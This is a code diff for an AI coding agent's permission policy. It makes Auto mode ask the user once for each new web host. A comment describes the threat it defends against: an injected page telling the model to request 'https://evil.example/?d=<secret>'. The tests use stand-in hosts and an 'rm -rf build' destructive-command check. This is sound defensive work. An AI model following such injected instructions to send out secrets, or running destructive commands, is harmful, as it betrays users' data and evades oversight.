@@ -271,9 +271,10 @@ pub enum PermissionMode {
     /// Read-only: changing files and running commands are refused, so the
     /// model can only investigate and propose a plan.
     Plan,
-    /// Edits, commands, web requests and MCP tools go ahead without asking.
-    /// Deny rules still refuse, and secrets, writes outside the workspace,
-    /// `.git` and destructive commands (delete, overwrite, force-push) still ask.
+    /// Edits, commands and MCP tools go ahead without asking. Deny rules still
+    /// refuse, and secrets, writes outside the workspace, `.git` and
+    /// destructive commands (delete, overwrite, force-push) still ask. So does
+    /// a web request to a host not yet allowed, once per host.
     Auto,
 }
 
@@ -469,7 +470,11 @@ impl Policy {
             .grants()
             .iter()
             .any(|g| matches!(g, Grant::Domain(d) if host_matches(host, d)));
-        if self.allowed_by_rule(&op) || granted || self.approving() {
+        // Auto mode does not cover this: a page the model was talking about can
+        // tell it to request `https://evil.example/?d=<secret>`, and the host is
+        // the only thing the policy sees. A new host asks once and can be
+        // remembered. `--yes` still approves, for runs nobody can answer.
+        if self.allowed_by_rule(&op) || granted || self.auto_approve {
             return Verdict::Allow;
         }
         ask(format!("connects to {host}"), Some(Grant::Domain(host.to_owned())))
@@ -1041,14 +1046,40 @@ mod tests {
         assert_eq!(policy.check(&Operation::Write(root.join("src/a.rs"))), Verdict::Allow);
         assert_eq!(policy.check(&Operation::Execute("cargo build".into())), Verdict::Allow);
         assert_eq!(policy.check(&Operation::Execute("cargo test | tail".into())), Verdict::Allow, "chained too");
-        assert_eq!(policy.check(&Operation::Fetch("docs.rs".into())), Verdict::Allow);
         assert_eq!(policy.check(&Operation::Mcp("server__tool".into())), Verdict::Allow);
         // Still asks:
+        assert!(is_ask(&policy.check(&Operation::Fetch("docs.rs".into())), true), "new web host");
         assert!(is_ask(&policy.check(&Operation::Write(root.join(".env"))), false), "secrets");
         assert!(is_ask(&policy.check(&Operation::Execute("rm -rf build".into())), false), "destructive");
         let outside = root.parent().unwrap().join("elsewhere.txt");
         assert!(is_ask(&policy.check(&Operation::Write(outside)), false), "outside the workspace");
         assert!(is_ask(&policy.check(&Operation::Write(root.join(".ant").join("lessons.md"))), false), "lessons");
+    }
+
+    #[test]
+    fn auto_mode_asks_once_per_web_host() {
+        let (_dir, _root, mut policy) = setup();
+        policy.set_mode(PermissionMode::Auto);
+        let v = policy.check(&Operation::Fetch("Evil.Example".into()));
+        let Verdict::Ask(Ask { remember: Some(g), .. }) = v else { panic!("{v:?}") };
+        assert_eq!(g, Grant::Domain("evil.example".into()));
+        policy.grant(g);
+        assert_eq!(policy.check(&Operation::Fetch("evil.example".into())), Verdict::Allow);
+        assert_eq!(policy.check(&Operation::Fetch("api.evil.example".into())), Verdict::Allow);
+        assert!(is_ask(&policy.check(&Operation::Fetch("other.example".into())), true));
+
+        // A rule allows without asking; a deny rule still refuses.
+        policy.set_rules(PermissionRules {
+            allow: vec![Rule::parse("fetch(docs.rs)").unwrap()],
+            deny: vec![Rule::parse("fetch(bad.example)").unwrap()],
+        });
+        assert_eq!(policy.check(&Operation::Fetch("docs.rs".into())), Verdict::Allow);
+        assert!(matches!(policy.check(&Operation::Fetch("bad.example".into())), Verdict::Deny(_)));
+
+        // `--yes` is for runs nobody can answer, so it still approves.
+        policy.set_rules(PermissionRules::default());
+        policy.set_auto_approve(true);
+        assert_eq!(policy.check(&Operation::Fetch("new.example".into())), Verdict::Allow);
     }
 
     #[test]
